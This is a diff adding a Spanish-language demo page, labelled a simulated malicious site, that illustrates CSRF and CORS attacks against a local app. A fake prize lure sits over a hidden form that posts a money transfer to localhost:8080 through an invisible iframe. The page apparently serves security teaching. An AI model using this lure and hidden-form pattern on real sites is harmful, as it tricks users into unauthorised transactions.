@@ -1,0 +1,49 @@
+<!doctype html>
+<html lang="es">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>¡Ganaste un premio!</title>
+  <style>
+    html { background: #1f1147; }
+    body { margin: 0; padding: 48px 20px; color: #fff; font-family: Inter, system-ui, sans-serif; }
+    main { max-width: 640px; margin: 0 auto; display: flex; flex-direction: column; gap: 20px; text-align: center; }
+    h1, h2, p { margin: 0; }
+    h1, h2 { font-family: 'Space Grotesk', system-ui, sans-serif; }
+    h1 { font-size: 44px; color: #fbbf24; }
+    h2 { font-size: 16px; margin-bottom: 10px; }
+    .kicker { font-size: 13px; font-weight: 600; color: #c4b5fd; }
+    .lead { color: #ddd6fe; }
+    .actions { display: flex; flex-wrap: wrap; gap: 12px; justify-content: center; }
+    button { min-height: 52px; padding: 0 24px; border: 2px solid #fbbf24; border-radius: 30px; background: transparent; color: #fbbf24; font: 600 16px Inter, system-ui, sans-serif; cursor: pointer; }
+    #claim { background: #fbbf24; color: #1f1147; }
+    section { background: #0b0620; border-radius: 12px; padding: 20px; text-align: left; }
+    pre { margin: 0; color: #86efac; font: 13px/1.6 'JetBrains Mono', monospace; white-space: pre-wrap; overflow-wrap: anywhere; }
+    iframe { display: none; }
+  </style>
+</head>
+<body>
+  <main>
+    <p class="kicker">Simulación de una página maliciosa</p>
+    <h1>¡Ganaste un premio!</h1>
+    <p class="lead">Solo tienes que pulsar un botón para reclamarlo.</p>
+    <div class="actions">
+      <button id="steal">Ver mi premio (CORS)</button>
+      <button id="claim">Reclamar premio (CSRF)</button>
+    </div>
+
+    <!-- CSRF: a hidden form the browser submits with the victim's cookie -->
+    <form id="csrf" action="http://localhost:8080/api/transfers" method="post" target="hidden">
+      <input type="hidden" name="to" value="3">
+      <input type="hidden" name="amount" value="100">
+    </form>
+    <iframe name="hidden" title="oculto"></iframe>
+
+    <section>
+      <h2>Lo que obtiene el atacante</h2>
+      <pre id="loot" aria-live="polite">Nada todavía.</pre>
+    </section>
+  </main>
+  <script src="/app.js"></script>
+</body>
+</html>
